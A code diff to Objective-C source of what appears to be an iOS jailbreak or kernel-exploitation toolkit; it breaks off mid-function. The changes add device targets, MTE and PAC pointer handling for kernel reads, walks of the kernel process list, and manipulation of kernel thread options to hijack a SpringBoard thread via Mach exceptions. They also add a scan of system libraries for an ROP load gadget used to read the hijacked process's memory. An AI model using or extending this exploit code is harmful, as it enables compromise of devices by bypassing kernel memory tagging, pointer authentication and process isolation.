@@ -1,4 +1,5 @@
 #import "duo_milestone.h"
+#import "../../../kexploit/terminus_backend.h"
 
 #import "offsets_24a94425.h"
 
@@ -90,9 +91,26 @@ uint32_t TerminusResolvedThreadROTaskOffset;
 uint32_t TerminusResolvedTaskSharedSlideOffset;
 
 static BOOL gRCDuoCleanupRequiresReboot;
+static pid_t gRCDuoCleanupRebootTargetPID;
+static _Atomic pid_t gRCTargetPIDHint;
+static _Thread_local BOOL gRCTargetPIDFromHint;
+static pid_t RCTargetPIDFromArguments(void);
+static BOOL RCTargetPIDWasHinted(void);
 
 BOOL TerminusDuoCleanupRequiresReboot(void) {
-    return gRCDuoCleanupRequiresReboot;
+    if (!gRCDuoCleanupRequiresReboot) return NO;
+    // The retained handler lives on the old SpringBoard target thread. If
+    // SpringBoard has restarted, that process/thread is gone; the latch should
+    // not force a device reboot when a new SpringBoard can be targeted.
+    if (gRCDuoCleanupRebootTargetPID > 0) {
+        pid_t current = RCTargetPIDFromArguments();
+        if (current > 0 && current != gRCDuoCleanupRebootTargetPID) {
+            gRCDuoCleanupRequiresReboot = NO;
+            gRCDuoCleanupRebootTargetPID = 0;
+            return NO;
+        }
+    }
+    return YES;
 }
 
 /* iPhone16,2 / 24A446 keeps the older 0xfffffff... kernel layout whose VA
@@ -102,7 +120,12 @@ BOOL TerminusDuoCleanupRequiresReboot(void) {
  * 0x43b4d965fc689380 -> 39-bit 0xffffffe5fc689380 (valid), 42-bit 0x165fc689380. */
 static BOOL RCIsOldKernelVALayout(void) {
     KRWDuoRemoteCallTarget target = KRWDuoRemoteCallCurrentTarget();
+    /* iPhone17,5 from Terminus PR #13, iPhone14,2 from PR #22: both are
+     * 39-bit 0xfffffff... kernels like iPhone16,2. */
     return target == KRWDuoRemoteCallTarget24A446H18Phone16 ||
+        target == KRWDuoRemoteCallTarget24A446H17Phone17_5 ||
+        target == KRWDuoRemoteCallTarget24A446H17Phone17_1 ||
+        target == KRWDuoRemoteCallTarget24A446H18Phone14 ||
         target == KRWDuoRemoteCallTarget24B156A13;
 }
 static uint64_t RCVAMask(void) {
@@ -662,38 +685,52 @@ static BOOL RCIsKernelPointer(uint64_t value) {
         (value & RCVASign()) != 0;
 }
 
-static BOOL RCPreservesKernelMTETags(void) {
-    // A19/A20 SPTM kernels (iPhone19,2 / 24A446 and iPhone19,4 / 24A94425)
-    // use MTE-tagged kernel pointers. Fluidity keeps those tag bits on the
-    // address passed to kernel reads; xpaci/canonicalization must not collapse
-    // them to 0xfffffe..., or the bulk-session memcpy panics on the tag check.
-    KRWDuoRemoteCallTarget target = KRWDuoRemoteCallCurrentTarget();
-    return target == KRWDuoRemoteCallTarget24A446 ||
-           target == KRWDuoRemoteCallTarget24A94425;
+/* iPhone18,x / iPhone19,x and iPad17,x+ tag kernel heap memory (MTE). */
+static BOOL RCKernelUsesMTE(void) {
+    static dispatch_once_t once;
+    static BOOL usesMTE;
+    dispatch_once(&once, ^{
+        char machine[64] = {0};
+        size_t size = sizeof(machine);
+        if (sysctlbyname("hw.machine", machine, &size, NULL, 0) != 0) return;
+        if (strncmp(machine, "iPhone", 6) == 0) {
+            usesMTE = atoi(machine + 6) >= 18;
+        } else if (strncmp(machine, "iPad", 4) == 0) {
+            usesMTE = atoi(machine + 4) >= 17;
+        }
+    });
+    return usesMTE;
+}
+
+/* On MTE kernels a heap pointer keeps its logical tag in bits 59:56 and the
+ * top nibble stays 0xf; PAC lives below the top byte.  RCCanonicalize sets
+ * the whole top byte to 0xff, which drops the tag: reading 0xfffffe1f51fb7220
+ * for the object at 0xf9fffe1f51fb7220 is a "Kernel tag check fault" panic
+ * (iPhone18,2, 2026-12-26).  Put the tag back after canonicalizing. */
+static uint64_t RCRestoreMTETag(uint64_t raw, uint64_t canonical) {
+    if (!canonical || !RCKernelUsesMTE()) {
+        return canonical;
+    }
+    // Kernel-image pointers are below the MTE heap window; their top bits are
+    // PAC/signature, not an MTE tag. For heap pointers the allocation tag is
+    // bits 59:56 even when the pointer is PAC-signed (top nibble != 0xf).
+    if (canonical < 0xfffffe0100000000ULL) {
+        return canonical;
+    }
+    return (canonical & ~kDuoTagMask) | (raw & kDuoTagMask);
 }
 
 static uint64_t RCPointerForAccess(uint64_t raw) {
     if (!raw) return 0;
-    if (RCPreservesKernelMTETags()) {
-        uint64_t canonical = RCCanonicalize(raw);
-        if (!RCIsKernelPointer(canonical)) return 0;
-        // Only wide-VA logical pointers (top nibble 0xf) carry a genuine MTE
-        // tag in bits 59:56. For PAC-signed inputs those bits are auth code;
-        // preserving them there would fabricate a wrong tag.
-        if (((raw >> 60) & 0xfULL) == 0xfULL) {
-            uint64_t tag = (raw >> 56) & 0x0fULL;
-            if (tag != 0x0fULL)
-                return (canonical & ~kDuoTagMask) | (tag << 56);
-        }
-        return canonical;
-    }
-    /* Always strip the ptrauth/tag bits before the value is used as an
+    /* Always strip the ptrauth bits before the value is used as an
      * address.  The old tag-tolerant RCIsKernelPointer let signed pointers
      * such as 0xf0fffe019eff4580 through unchanged, and the following krw
-     * read then faulted at that signed address. */
+     * read then faulted at that signed address.  That was a device without
+     * MTE, where the top byte is PAC.  On MTE devices the tag nibble is part
+     * of the address and is kept (RCRestoreMTETag). */
     uint64_t canonical = RCCanonicalize(raw);
     if (!RCIsKernelPointer(canonical)) return 0;
-    return canonical;
+    return RCRestoreMTETag(raw, canonical);
 }
 
 static uint8_t gRCDuoLocalThreadTag = 0;
@@ -734,11 +771,11 @@ static uint64_t RCDecodeSMRPointer(uint64_t raw) {
         value = (value & ~0x3fffULL & ~sign) | sign;
     } else {
         value &= ~0x1fULL;
+        /* Unencoded form: the raw value is a plain heap pointer, so it
+         * carries the MTE tag like any other. */
+        return RCRestoreMTETag(raw, RCCanonicalize(value));
     }
     uint64_t canonical = RCCanonicalize(value);
-    if (RCPreservesKernelMTETags()) {
-        return (canonical & ~kDuoTagMask) | (raw & kDuoTagMask);
-    }
     return canonical;
 }
 
@@ -815,15 +852,18 @@ static krw_log_block_t gRCProcFindLogger;
  * proc + proc_task form the rest of the RemoteCall code uses.
  */
 static void RCDeriveProcTaskOffset(uint64_t proc) {
-    if (KRWDuoRemoteCallCurrentTarget() !=
-            KRWDuoRemoteCallTarget24A446H18Phone16 ||
+    /* iPhone14,2 (Terminus PR #22) also ships proc_task = 0. */
+    if ((KRWDuoRemoteCallCurrentTarget() !=
+             KRWDuoRemoteCallTarget24A446H18Phone16 &&
+         KRWDuoRemoteCallCurrentTarget() !=
+             KRWDuoRemoteCallTarget24A446H18Phone14) ||
         TerminusResolvedProcTaskOffset != 0 || !RCIsKernelPointer(proc)) {
         return;
     }
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
     uint64_t ro = 0, task = 0;
     NSError *roError = nil;
-    if (!RCRead64(proc + o->proc_ro, &ro, &roError, @"proc.p_proc_ro") ||
+    if (!RCReadPointer(proc + o->proc_ro, &ro, &roError, @"proc.p_proc_ro") ||
         !RCIsKernelPointer(ro)) {
         RCLog(gRCProcFindLogger,
               @"RC DUO PROC-FIND proc_task_derive ro_failed proc=0x%016llx ro=0x%016llx err=%@",
@@ -832,7 +872,7 @@ static void RCDeriveProcTaskOffset(uint64_t proc) {
         return;
     }
     NSError *taskError = nil;
-    if (!RCRead64(ro + 0x8, &task, &taskError, @"proc_ro.pr_task") ||
+    if (!RCReadPointer(ro + 0x8, &task, &taskError, @"proc_ro.pr_task") ||
         !RCIsKernelPointer(task) || task <= proc || task - proc > 0x10000) {
         RCLog(gRCProcFindLogger,
               @"RC DUO PROC-FIND proc_task_derive task_failed proc=0x%016llx ro=0x%016llx task=0x%016llx err=%@",
@@ -1020,47 +1060,187 @@ allproc:
     return NO;
 }
 
-static BOOL RCResolveProcByName(const char *wanted, uint64_t slide,
-                                uint64_t *procOut, pid_t *pidOut,
-                                NSError **error) {
+/* A13 has no verified PID hash descriptor, so both the self and target PID
+ * lookups used to walk allproc separately (22s + 59s in the measured run).
+ * Resolve both in one list walk; the target-session p_comm check still rejects
+ * a stale hint. Returns YES only when both PIDs were found, but writes each
+ * proc as soon as it is seen so the caller can fall back to the name walk. */
+static BOOL RCResolveProcPairByPID(pid_t firstPID, pid_t secondPID,
+                                   uint64_t slide,
+                                   uint64_t *firstProcOut,
+                                   uint64_t *secondProcOut,
+                                   NSError **error) {
+    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    if (firstProcOut) *firstProcOut = 0;
+    if (secondProcOut) *secondProcOut = 0;
+    if (!firstProcOut || !secondProcOut || firstPID <= 1 || secondPID <= 1) {
+        return NO;
+    }
+    if (o->pid_hash_descriptor != 0) return NO;
+
+    NSError *fallbackError = nil;
+    uint64_t raw = 0;
+    if (!RCRead64(o->allproc + slide, &raw, &fallbackError,
+                  @"allproc head")) {
+        if (error) *error = fallbackError;
+        return NO;
+    }
+    uint64_t proc = RCPointerForAccess(raw);
+    if (!RCIsKernelPointer(proc)) {
+        if (error) *error = RCError(25, @"allproc head is not a kernel pointer");
+        return NO;
+    }
+    RCDeriveProcTaskOffset(proc);
+    BOOL firstFound = NO, secondFound = NO;
+    unsigned index = 0;
+    for (; index < 4096 && RCIsKernelPointer(proc); ++index) {
+        uint32_t pid = UINT32_MAX;
+        NSError *pidError = nil;
+        if (!RCRead32(proc + o->proc_pid, &pid, &pidError,
+                      @"allproc pair proc pid")) {
+            break;
+        }
+        if (!firstFound && pid == (uint32_t)firstPID) {
+            *firstProcOut = proc;
+            firstFound = YES;
+        }
+        if (!secondFound && pid == (uint32_t)secondPID) {
+            *secondProcOut = proc;
+            secondFound = YES;
+        }
+        if (firstFound && secondFound) {
+            RCLog(gRCProcFindLogger,
+                  @"RC DUO PROC-FIND pair first=%d second=%d walked=%u",
+                  (int)firstPID, (int)secondPID, index + 1);
+            return YES;
+        }
+        NSError *nextError = nil;
+        if (!RCRead64(proc + o->proc_list_next, &raw, &nextError,
+                      @"allproc pair next")) {
+            break;
+        }
+        uint64_t next = RCPointerForAccess(raw);
+        if (!raw || next == proc || !RCIsKernelPointer(next)) break;
+        proc = next;
+    }
+    if (error) *error = RCError(26, [NSString stringWithFormat:
+        @"allproc pair first=%d second=%d not found after %u",
+        (int)firstPID, (int)secondPID, index]);
+    return NO;
+}
+
+/* Walks p_list.le_next from `start` looking for p_comm == wanted.  Returns
+ * YES when found; *walked says how many procs were visited.  A read error
+ * stops the walk and is reported through `error`. */
+static BOOL RCWalkProcListForName(const char *wanted, uint64_t start,
+                                  uint64_t *procOut, pid_t *pidOut,
+                                  unsigned *walked, NSError **error) {
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
     uint64_t raw = 0;
-    if (!wanted || !*wanted ||
-        !RCRead64(o->allproc + slide, &raw, error,
-                  @"allproc.lh_first")) return NO;
-    uint64_t proc = RCPointerForAccess(raw);
-    for (unsigned index = 0; index < 4096 && RCIsKernelPointer(proc);
-         ++index) {
+    uint64_t proc = start;
+    unsigned index = 0;
+    for (; index < 4096 && RCIsKernelPointer(proc); ++index) {
         char name[17] = {0};
         uint32_t pid = 0;
         if (!RCRead(proc + o->proc_name, name, sizeof(name) - 1, error,
                     @"proc.p_comm") ||
             !RCRead32(proc + o->proc_pid, &pid, error, @"proc.p_pid")) {
-            return NO;
+            break;
         }
         if (strncmp(name, wanted, sizeof(name) - 1) == 0) {
             *procOut = proc;
             if (pidOut) *pidOut = (pid_t)pid;
+            if (walked) *walked = index + 1;
             return YES;
         }
         if (!RCRead64(proc + o->proc_list_next, &raw, error,
-                      @"proc.p_list.le_next")) return NO;
-        if (!raw) break;
+                      @"proc.p_list.le_next")) break;
+        if (!raw) { ++index; break; }
         uint64_t next = RCPointerForAccess(raw);
-        if (next == proc) break;
+        if (next == proc) { ++index; break; }
         proc = next;
     }
-    if (error) *error = RCError(24, [NSString stringWithFormat:
-        @"process %s was absent from allproc", wanted]);
+    if (walked) *walked = index;
     return NO;
 }
 
+/* By-name lookup.  allproc is LIST_INSERT_HEAD, so every process older than
+ * Cyanide -- SpringBoard included -- is reachable through le_next from our
+ * own proc, which the verified PID hash already resolved.  Walk from there
+ * first: it needs neither the allproc static address (inferred, not
+ * verified, on some targets such as iPhone16,2 / 24A446) nor its head read.
+ * The allproc walk stays as the fallback. */
+static BOOL RCResolveProcByName(const char *wanted, uint64_t slide,
+                                uint64_t selfProc,
+                                uint64_t *procOut, pid_t *pidOut,
+                                NSError **error) {
+    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    if (!wanted || !*wanted) return NO;
+    unsigned selfWalked = 0, allprocWalked = 0;
+    NSError *selfError = nil, *allprocError = nil;
+    if (selfProc &&
+        RCWalkProcListForName(wanted, selfProc, procOut, pidOut,
+                              &selfWalked, &selfError)) {
+        RCLog(gRCProcFindLogger,
+              @"RC DUO PROC-FIND name=%s via=self walked=%u",
+              wanted, selfWalked);
+        if (error) *error = nil;
+        return YES;
+    }
+    uint64_t raw = 0;
+    if (o->allproc &&
+        RCRead64(o->allproc + slide, &raw, &allprocError,
+                 @"allproc.lh_first")) {
+        uint64_t head = RCPointerForAccess(raw);
+        if (RCWalkProcListForName(wanted, head, procOut, pidOut,
+                                  &allprocWalked, &allprocError)) {
+            RCLog(gRCProcFindLogger,
+                  @"RC DUO PROC-FIND name=%s via=allproc walked=%u",
+                  wanted, allprocWalked);
+            if (error) *error = nil;
+            return YES;
+        }
+    }
+    NSString *detail = [NSString stringWithFormat:
+        @"walked %u from self, %u from allproc 0x%016llx; p_comm +0x%x%@%@",
+        selfWalked, allprocWalked,
+        (unsigned long long)(o->allproc ? o->allproc + slide : 0),
+        o->proc_name,
+        selfError ? [@"; self: " stringByAppendingString:
+                        selfError.localizedDescription ?: @"?"] : @"",
+        allprocError ? [@"; allproc: " stringByAppendingString:
+                           allprocError.localizedDescription ?: @"?"] : @""];
+    RCLog(gRCProcFindLogger, @"RC DUO PROC-FIND name=%s not_found %@",
+          wanted, detail);
+    if (error) *error = RCError(24, [NSString stringWithFormat:
+        @"process %s was absent from allproc (%@)", wanted, detail]);
+    return NO;
+}
+
+void krw_duo_set_target_pid_hint(pid_t pid) {
+    atomic_store_explicit(&gRCTargetPIDHint, pid > 1 ? pid : 0,
+                          memory_order_relaxed);
+}
+
 static pid_t RCTargetPIDFromArguments(void) {
+    gRCTargetPIDFromHint = NO;
     NSArray<NSString *> *arguments = NSProcessInfo.processInfo.arguments;
     NSUInteger index = [arguments indexOfObject:@"--rc-target-pid"];
-    if (index == NSNotFound || index + 1 >= arguments.count) return -1;
-    NSInteger value = arguments[index + 1].integerValue;
-    return value > 1 && value <= INT32_MAX ? (pid_t)value : -1;
+    if (index != NSNotFound && index + 1 < arguments.count) {
+        NSInteger value = arguments[index + 1].integerValue;
+        return value > 1 && value <= INT32_MAX ? (pid_t)value : -1;
+    }
+    pid_t hint = atomic_load_explicit(&gRCTargetPIDHint,
+                                      memory_order_relaxed);
+    if (hint > 1) {
+        gRCTargetPIDFromHint = YES;
+        return hint;
+    }
+    return -1;
+}
+
+static BOOL RCTargetPIDWasHinted(void) {
+    return gRCTargetPIDFromHint;
 }
 
 static BOOL RCResolvePortKobject(uint64_t selfTask, mach_port_t name,
@@ -6656,81 +6836,63 @@ static BOOL RCPrepareCrossProcessExceptionReply(
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
     uint64_t replyOptions = originalOptions;
     /*
-     * A13/24B156 target thread_options is not a fixed word across a session:
-     * e.g. 0x1000002 at the preflight, 0x6d2c after the first general call,
-     * 0x77b4 during the final layout stages.  The H18 path can restore its
-     * pre-arming word because that target stays at 0x1000002; the A13 H12
-     * carrier rejects a lower write.  Read the parked target's current word
-     * for each reply and only clear the in-exception bit, preserving every
-     * other bit.  The target is already parked at its 0x401 return trap, so
-     * the read runs through the live post-TRO allocation, not the retired
-     * discovery threads_ro.
+     * A13/24B156 thread_options is not a fixed word across a session (e.g.
+     * 0x1000002 at the preflight, 0x6d2c after the first call), so read the
+     * parked target's current word and clear only the in-exception bit.
+     *
+     * Do it all inside one worker read session: a read outside a session
+     * takes about ten seconds on this chip while SpringBoard is held, and a
+     * write inside one is read back, and rolled back if it is wrong. The
+     * general session already keeps a session open; otherwise open one here
+     * and close it before the drain below.
      */
+    BOOL ownsReadSession = NO;
     if (KRWDuoRemoteCallCurrentTarget() ==
             KRWDuoRemoteCallTarget24B156A13) {
-        /*
-         * Read the kernel thread-options qword directly through the app's
-         * KRW instead of opening a worker read session.  The general session
-         * owns a persistent worker read session for target memory and the
-         * worker's target call script is pending here; beginning another
-         * session returns "invalid worker read-session begin" and then every
-         * target malloc/read/class lookup fails with that same error.  The
-         * thread object is kernel memory, so the direct read avoids touching
-         * the worker read-session state entirely.
-         */
+        RCDuoWorkerIO *io = gRCDuoWorkerIO;
+        const BOOL workerReady = io && io->fd >= 0;
+        if (workerReady && !io->readSessionActive) {
+            NSError *beginError = nil;
+            ownsReadSession = RCDuoWorkerIOReadSessionBegin(io, &beginError);
+            if (!ownsReadSession) {
+                RCLog(logger,
+                    @"RC DUO A13 STATE_REPLY_OPTIONS phase=%@ session=0 error=%@",
+                    phase, beginError.localizedDescription ?: @"unknown");
+            }
+        }
         uint64_t liveOptions = 0;
-        int status = krw_kreadbuf(kernelThread + o->thread_options,
-                                  &liveOptions, sizeof(liveOptions));
-        if (status != KRWStatusOK) {
-            if (error) *error = RCError(status, [NSString stringWithFormat:
-                @"A13 live target thread options direct read failed: %@",
-                krw_last_error().length ? krw_last_error() : @"unknown error"]);
+        if (!RCRead64(kernelThread + o->thread_options, &liveOptions, error,
+                      [phase stringByAppendingString:
+                          @" live thread options"])) {
+            if (ownsReadSession) RCDuoWorkerIOReadSessionEnd(io, NULL);
             return NO;
         }
         replyOptions = liveOptions & ~(uint64_t)RCThreadInMachException;
         RCLog(logger,
-            @"RC DUO A13 STATE_REPLY_OPTIONS phase=%@ original=0x%016llx live=0x%016llx reply=0x%016llx",
+            @"RC DUO A13 STATE_REPLY_OPTIONS phase=%@ original=0x%016llx live=0x%016llx reply=0x%016llx session=%d",
             phase, (unsigned long long)originalOptions,
             (unsigned long long)liveOptions,
-            (unsigned long long)replyOptions);
-
-        /*
-         * The A13 thread_options word is volatile across the target call
-         * (observed 0xdb73 at the read, 0x648b by the time the worker wrote).
-         * The H12 carrier rejects a lower write, so writing the stale
-         * in-exception-cleared value fails.  The kernel clears the
-         * in-exception bit itself before the reply here; re-read at the write
-         * point and skip the write entirely when that bit is already clear.
-         */
-        uint64_t currentOptions = 0;
-        status = krw_kreadbuf(kernelThread + o->thread_options,
-                              &currentOptions, sizeof(currentOptions));
-        if (status != KRWStatusOK) {
-            if (error) *error = RCError(status, [NSString stringWithFormat:
-                @"A13 target thread options re-read failed: %@",
-                krw_last_error().length ? krw_last_error() : @"unknown error"]);
-            return NO;
+            (unsigned long long)replyOptions,
+            workerReady && io->readSessionActive);
+        if (liveOptions == replyOptions) {
+            // The bit is already clear; there is nothing to write.
+            return !ownsReadSession || RCDuoWorkerIOReadSessionEnd(io, error);
         }
-        if (!(currentOptions & (uint64_t)RCThreadInMachException)) {
-            RCLog(logger,
-                @"RC DUO A13 STATE_REPLY_OPTIONS phase=%@ current=0x%016llx in_exception=0 write_skipped=1",
-                phase, (unsigned long long)currentOptions);
-            return YES;
-        }
-        replyOptions = currentOptions & ~(uint64_t)RCThreadInMachException;
-        RCLog(logger,
-            @"RC DUO A13 STATE_REPLY_OPTIONS phase=%@ current=0x%016llx in_exception=1 reply=0x%016llx",
-            phase, (unsigned long long)currentOptions,
-            (unsigned long long)replyOptions);
     }
     if (replyOptions & RCThreadInMachException) {
         if (error) *error = RCError(109,
             @"target was already handling a Mach exception before arming");
         return NO;
     }
-    if (!RCWrite64(kernelThread + o->thread_options, replyOptions,
-                   error, [phase stringByAppendingString:
-                       @" TH_IN_MACH_EXCEPTION clear"]) ||
+    BOOL cleared = RCWrite64(kernelThread + o->thread_options, replyOptions,
+                             error, [phase stringByAppendingString:
+                                 @" TH_IN_MACH_EXCEPTION clear"]);
+    if (ownsReadSession &&
+        !RCDuoWorkerIOReadSessionEnd(gRCDuoWorkerIO,
+                                     cleared ? error : NULL)) {
+        cleared = NO;
+    }
+    if (!cleared ||
         !RCQuiesceTransport(180000, logger, error,
                             [@"state-reply-" stringByAppendingString:phase])) {
         return NO;
@@ -9230,11 +9392,25 @@ static BOOL RCDuoTranslateSharedCacheAddress(
 static BOOL RCDuoTimingEnabled(void) {
     static int enabled = -1;
     if (enabled < 0) {
-        enabled = [[NSUserDefaults standardUserDefaults]
-                   boolForKey:@"CyanideDuoTiming"] ? 1 : 0;
+        /* "CyanideDuoTiming" has no UI; Settings -> Verbose logging
+         * ("VerboseLoggingEnabled") is the switch people actually have. */
+        NSUserDefaults *defaults = [NSUserDefaults standardUserDefaults];
+        enabled = ([defaults boolForKey:@"CyanideDuoTiming"] ||
+                   [defaults boolForKey:@"VerboseLoggingEnabled"]) ? 1 : 0;
     }
     return enabled == 1;
 }
+
+/* Per-dispatch phase totals, summed by the general session for each command
+ * so a log shows where a tweak's time goes (see RC DUO GENERAL_CMD). Only the
+ * general-session thread dispatches while a command runs. */
+typedef struct {
+    unsigned calls;
+    double totalMs, translateMs, prepareMs, replyMs, waitMs;
+} RCDuoDispatchTotals;
+static RCDuoDispatchTotals gRCDuoDispatchTotals;
+/* x1 at the return trap of the last successful dispatch (pair-load reads). */
+static uint64_t gRCDuoLastReturnX1;
 
 static BOOL RCDuoRemoteDispatch(
     RCDuoPACSigner *signer, uint64_t targetThread,
@@ -9307,6 +9483,15 @@ static BOOL RCDuoRemoteDispatch(
                          error, label)) return NO;
     CFAbsoluteTime timingWaited = timing ? CFAbsoluteTimeGetCurrent() : 0;
     if (timing) {
+        gRCDuoDispatchTotals.calls++;
+        gRCDuoDispatchTotals.totalMs += (timingWaited - timingStart) * 1000.0;
+        gRCDuoDispatchTotals.translateMs +=
+            (timingTranslated - timingStart) * 1000.0;
+        gRCDuoDispatchTotals.prepareMs +=
+            (timingPrepared - timingTranslated) * 1000.0;
+        gRCDuoDispatchTotals.replyMs +=
+            (timingReplied - timingPrepared) * 1000.0;
+        gRCDuoDispatchTotals.waitMs += (timingWaited - timingReplied) * 1000.0;
         RCLog(logger,
             @"RC DUO PHASE label=%@ total_ms=%.1f translate_ms=%.1f prepare_ms=%.1f reply_ms=%.1f wait_ms=%.1f",
             label,
@@ -9331,6 +9516,7 @@ static BOOL RCDuoRemoteDispatch(
         return NO;
     }
     if (result) *result = next.state.x[0];
+    gRCDuoLastReturnX1 = next.state.x[1];
     return YES;
 }
 
@@ -9392,8 +9578,11 @@ static BOOL RCDuoRemotePhasePause(
      * overlay can suspend SpringBoard past its watchdog deadline.  Reject
      * that phase before replying to the pending exception.  The overlay path
      * below commits through SpringBoard's restored outer run loop instead. */
-    if (KRWDuoRemoteCallCurrentTarget() ==
-            KRWDuoRemoteCallTarget24A446 &&
+    /* iPhone19,3 shares the 24A446 x1 kernel and SpringBoard build
+     * (Terminus PR #21). */
+    KRWDuoRemoteCallTarget duoTarget = KRWDuoRemoteCallCurrentTarget();
+    if ((duoTarget == KRWDuoRemoteCallTarget24A446 ||
+         duoTarget == KRWDuoRemoteCallTarget24A446ProMax) &&
         [phase isEqualToString:@"phase-3-commit"]) {
         if (error) *error = RCError(170,
             @"24A446 final nested run loop is disabled");
@@ -9492,6 +9681,19 @@ static BOOL RCDuoRunOverlay(
         RTLD_DEFAULT, "kCFRunLoopDefaultMode");
     uint64_t runLoopMode = runLoopModeSymbol ?
         *(uint64_t *)runLoopModeSymbol : 0;
+    /* Terminus PR #22: on the A15 (iPhone14,2) the nested default-mode pause
+     * did not refresh SpringBoard's watchdog check-in. Use common mode there
+     * so the pauses return at once; the run stays inside the watchdog window
+     * through the read session kept open from the first exception. */
+    void *runLoopCommonModeSymbol = dlsym(
+        RTLD_DEFAULT, "kCFRunLoopCommonModes");
+    uint64_t runLoopCommonMode = runLoopCommonModeSymbol ?
+        *(uint64_t *)runLoopCommonModeSymbol : 0;
+    const BOOL useCommonRunLoopMode =
+        KRWDuoRemoteCallCurrentTarget() ==
+            KRWDuoRemoteCallTarget24A446H18Phone14 &&
+        runLoopCommonMode != 0;
+    if (useCommonRunLoopMode) runLoopMode = runLoopCommonMode;
     if (!objcMsgSend || !mallocFn || !memsetFn || !setjmpFn ||
         !difftimeFn || !atofFn || !runLoopFn || !runLoopMode) {
         if (error) *error = RCError(164,
@@ -9500,7 +9702,10 @@ static BOOL RCDuoRunOverlay(
     }
     if (!RCDuoTranslateSharedCacheAddress(
             signer, runLoopMode, NO, &runLoopMode, error,
-            @"kCFRunLoopDefaultMode")) return NO;
+            useCommonRunLoopMode ? @"kCFRunLoopCommonModes" :
+                @"kCFRunLoopDefaultMode")) return NO;
+    RCLog(logger, @"RC DUO RUNLOOP mode=%@ address=0x%016llx",
+          useCommonRunLoopMode ? @"common" : @"default", runLoopMode);
 
     uint64_t appClass = RCDuoClass(signer, "UIApplication");
     uint64_t windowClass = RCDuoClass(signer, "UIWindow");
@@ -10354,6 +10559,62 @@ static uint64_t RCDuoFindTargetLoadGadget(uint8_t *argumentRegister,
     return 0;
 }
 
+/* Same search as RCDuoFindTargetLoadGadget, for "ldp x0, x1, [xN]; ret"
+ * (N in x2..x7, so the base is not one of the destinations). One remote call
+ * then returns 16 bytes instead of 8. Returns 0 when none exists; callers
+ * fall back to the 8-byte gadget. */
+static uint64_t RCDuoFindTargetPairLoadGadget(uint8_t *argumentRegister) {
+    static dispatch_once_t once;
+    static uint64_t cached = 0;
+    static uint8_t cachedArg = 0;
+    dispatch_once(&once, ^{
+        uint32_t imageCount = _dyld_image_count();
+        for (uint32_t i = 0; i < imageCount && !cached; ++i) {
+            const char *name = _dyld_get_image_name(i);
+            if (!name || (!strstr(name, "/usr/lib/") &&
+                          !strstr(name, "/System/Library/"))) continue;
+            const struct mach_header_64 *hdr =
+                (const struct mach_header_64 *)_dyld_get_image_header(i);
+            if (!hdr || hdr->magic != MH_MAGIC_64) continue;
+            intptr_t slide = _dyld_get_image_vmaddr_slide(i);
+            const struct load_command *cmd = (const struct load_command *)
+                ((const uint8_t *)hdr + sizeof(*hdr));
+            for (uint32_t c = 0; c < hdr->ncmds && !cached; ++c) {
+                if (cmd->cmd == LC_SEGMENT_64) {
+                    const struct segment_command_64 *seg =
+                        (const struct segment_command_64 *)cmd;
+                    if ((seg->initprot & VM_PROT_EXECUTE) &&
+                        seg->filesize >= 8) {
+                        const uint8_t *base = (const uint8_t *)(uintptr_t)
+                            (slide + seg->vmaddr);
+                        for (uint64_t off = 0;
+                             off + 8 <= seg->filesize && !cached; off += 4) {
+                            uint32_t second = 0, first = 0;
+                            memcpy(&second, base + off + 4, sizeof(second));
+                            if (second != UINT32_C(0xD65F03C0)) continue;
+                            memcpy(&first, base + off, sizeof(first));
+                            for (uint8_t n = 2; n < 8; ++n) {
+                                /* LDP x0, x1, [xN] (64-bit, imm7 = 0) */
+                                if (first != (UINT32_C(0xA9400000) |
+                                              (UINT32_C(1) << 10) |
+                                              ((uint32_t)n << 5))) continue;
+                                cached = (uint64_t)(uintptr_t)(base + off);
+                                cachedArg = n;
+                                break;
+                            }
+                        }
+                    }
+                }
+                if (!cmd->cmdsize) break;
+                cmd = (const struct load_command *)((const uint8_t *)cmd +
+                                                    cmd->cmdsize);
+            }
+        }
+    });
+    if (argumentRegister) *argumentRegister = cachedArg;
+    return cached;
+}
+
 // Probe target-side memory access from inside a Duo target session. The
 // target mallocs and memsets its own buffer; the app reads it back through the
 // load gadget. This validates the carrier the static-tweak r_* layer needs,
@@ -10524,23 +10785,32 @@ static BOOL RCDuoGeneralReadTarget(
     if (!size) return YES;
     uint8_t *dst = (uint8_t *)buffer;
     size_t offset = 0;
+    uint8_t pairArg = 0;
+    const uint64_t pairGadget = RCDuoFindTargetPairLoadGadget(&pairArg);
     while (offset < size) {
         uint64_t current = address + (uint64_t)offset;
         uint64_t aligned = current & ~UINT64_C(7);
-        uint64_t value = 0;
+        size_t base = (size_t)(current - aligned);
+        /* Load 16 bytes only when the second word holds requested bytes, so
+         * the target never reads past the caller's range (an unmapped next
+         * page would crash SpringBoard). */
+        const BOOL pair = pairGadget && base + (size - offset) > 8;
+        uint64_t words[2] = {0, 0};
         uint64_t args[8] = {0, 0, 0, 0, 0, 0, 0, 0};
-        args[gadgetArg] = aligned;
+        args[pair ? pairArg : gadgetArg] = aligned;
         if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
-                exceptionPort, pending, pendingActive, gadget, args, 8,
-                NULL, 0, &value, logger, error,
-                @"general-session:read")) {
+                exceptionPort, pending, pendingActive,
+                pair ? pairGadget : gadget, args, 8,
+                NULL, 0, &words[0], logger, error,
+                pair ? @"general-session:read16" : @"general-session:read")) {
             return NO;
         }
-        uint8_t bytes[8];
-        memcpy(bytes, &value, sizeof(bytes));
-        size_t base = (size_t)(current - aligned);
+        if (pair) words[1] = gRCDuoLastReturnX1;
+        uint8_t bytes[16];
+        memcpy(bytes, words, sizeof(bytes));
+        const size_t span = pair ? 16 : 8;
         size_t count = size - offset;
-        if (count > sizeof(bytes) - base) count = sizeof(bytes) - base;
+        if (count > span - base) count = span - base;
         memcpy(dst + offset, bytes + base, count);
         offset += count;
     }
@@ -10709,6 +10979,10 @@ static BOOL RCDuoGeneralSessionLoop(
         BOOL ok = NO;
         NSError *commandError = nil;
         uint64_t result = 0;
+        const BOOL timing = RCDuoTimingEnabled();
+        const CFAbsoluteTime commandStart =
+            timing ? CFAbsoluteTimeGetCurrent() : 0;
